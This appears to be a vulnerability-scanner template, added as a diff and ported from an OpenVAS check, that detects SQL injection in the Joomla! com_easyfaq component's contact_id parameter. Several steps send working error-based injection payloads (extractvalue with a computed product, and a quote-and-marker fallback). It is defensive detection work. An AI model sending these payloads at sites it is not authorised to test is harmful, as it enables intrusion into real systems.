@@ -1,0 +1,182 @@
+# Joomla! com_easyfaq component 'contact_id' SQL injection (no CVE)
+#
+# The component view (index.php?option=com_easyfaq&task=view&contact_id=<n>)
+# pastes the contact_id request value into its query; Joomla prints the failed query ("You have an error in your SQL
+# syntax").
+#
+# Detection (benign, read-only), for the web root and /joomla:
+#   1. contact_id=1 AND extractvalue(1,concat(0x7e,<a>*<b>)) (numeric) and contact_id=1' AND extractvalue(...) AND '1'='1
+#      (quoted): the database raises "XPATH syntax error: '~<a×b>'". The product of two random 6-digit
+#      operands is not in the request, so a page that only echoes the URL cannot produce it. QoD 97.
+#   2. Fallback (MySQL < 5.1 has no EXTRACTVALUE): contact_id=1'<random marker> must return a MySQL "SQL syntax" error
+#      quoting the marker while the control contact_id=1 answers without any SQL error. QoD 75.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_joomla_com_easyfaq_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement: database-computed proof, random marker and an error-free control instead of a fixed error match.
+uid: bb7a41a8-b75f-49d4-82b6-6490126fd616
+name: "Joomla! com_easyfaq component contact_id SQL injection"
+description: |
+  Tests the EasyFAQ component for Joomla! (com_easyfaq) for SQL injection through the contact_id parameter of its
+  view. In the web root and in /joomla, the test requests the view with a contact_id value that makes
+  the database raise an XPath error carrying the product of two random numbers, in both a numeric and a quoted
+  query context. The correct product in the page confirms that the database ran the injected expression; the
+  product is not part of the request, so a page that only echoes the URL is not reported. On databases without
+  the EXTRACTVALUE function, the test instead reports a MySQL syntax error that quotes a random marker sent after
+  a single quote, provided the same view with a plain numeric id shows no SQL error. The probes read no table row
+  and change nothing.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.25
+tags: [joomla, com_easyfaq, php, mysql, sqli, error-based, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100000, 999999), tag: "Noctis" + rand_str(10) }'
+    store_as: m
+
+  - id: mint-product
+    action: script
+    code: '"" + (m.a * m.b)'
+    store_as: prod
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-qod
+    action: set_var
+    var_name: lvl
+    var_value: 0
+
+  - id: init-num-r
+    action: set_var
+    var_name: num_r
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: dir
+
+  - id: init-quo-r
+    action: set_var
+    var_name: quo_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-mark-r
+    action: set_var
+    var_name: mark_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl-r
+    action: set_var
+    var_name: ctl_r
+    var_value: {status: 0, body: ""}
+
+  - id: inject-numeric
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_easyfaq&task=view&contact_id=1%20AND%20extractvalue(1,concat(0x7e,{{m.a}}*{{m.b}}))"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: num_r
+
+  - id: verdict-numeric
+    action: script
+    code: |
+      if proof == "" && type_of(num_r.body) == "string" && egrep("XPATH syntax error: (?:'|&#0?39;|&#x27;|&apos;)?~" + prod + "(?:[^0-9]|$)", num_r.body) != "" { "XPATH syntax error: ~" + prod } else { proof }
+    store_as: proof
+
+  - id: inject-quoted
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_easyfaq&task=view&contact_id=1%27%20AND%20extractvalue(1,concat(0x7e,{{m.a}}*{{m.b}}))%20AND%20%271%27=%271"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: quo_r
+
+  - id: verdict-quoted
+    action: script
+    code: |
+      if proof == "" && type_of(quo_r.body) == "string" && egrep("XPATH syntax error: (?:'|&#0?39;|&#x27;|&apos;)?~" + prod + "(?:[^0-9]|$)", quo_r.body) != "" { "XPATH syntax error: ~" + prod } else { proof }
+    store_as: proof
+
+  - id: mark-qod
+    action: script
+    code: 'if proof != "" { 97 } else { 0 }'
+    store_as: lvl
+
+  - id: inject-marker
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_easyfaq&task=view&contact_id=1%27{{m.tag}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == ""'
+    store_as: mark_r
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php?option=com_easyfaq&task=view&contact_id=1"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'proof == "" && mark_r.status != 0'
+    store_as: ctl_r
+
+  - id: verdict-marker
+    action: script
+    code: |
+      let mb = if type_of(mark_r.body) == "string" { mark_r.body } else { "" };
+      let cb = if type_of(ctl_r.body) == "string" { ctl_r.body } else { "" };
+      if proof == "" && ctl_r.status != 0 && egrep("You have an error in your SQL syntax;[^\\n]*" + m.tag, mb) != "" && egrep("You have an error in your SQL syntax", cb) == "" { "SQL syntax error quoting " + m.tag } else { proof }
+    store_as: proof
+
+  - id: mark-qod2
+    action: script
+    code: 'if proof == "" { 0 } else if lvl == 97 { 97 } else { 75 }'
+    store_as: lvl
+
+  - id: report-strong
+    action: match
+    source: proof
+    pattern: 'XPATH syntax error'
+    condition: 'lvl == 97'
+    on_match:
+      finding:
+        title: "Joomla! com_easyfaq component contact_id SQL injection"
+        description: "The contact_id parameter of the EasyFAQ component made the database evaluate an injected expression and print its computed result in an error message. The parameter is injectable."
+        remediation: "Remove or update the EasyFAQ component (com_easyfaq) and turn off database error display."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "{{proof}} ({{dir}}/index.php?option=com_easyfaq, contact_id parameter)"
+      stop: true
+
+  - id: report-weak
+    action: match
+    source: proof
+    pattern: 'SQL syntax error quoting'
+    condition: 'lvl == 75'
+    on_match:
+      finding:
+        title: "Joomla! com_easyfaq component contact_id SQL injection"
+        description: "A single quote in the contact_id parameter of the EasyFAQ component produced a MySQL syntax error quoting a random marker, while a plain numeric id produced none. The parameter is injectable."
+        remediation: "Remove or update the EasyFAQ component (com_easyfaq) and turn off database error display."
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "{{proof}} ({{dir}}/index.php?option=com_easyfaq, contact_id parameter)"
+      stop: true
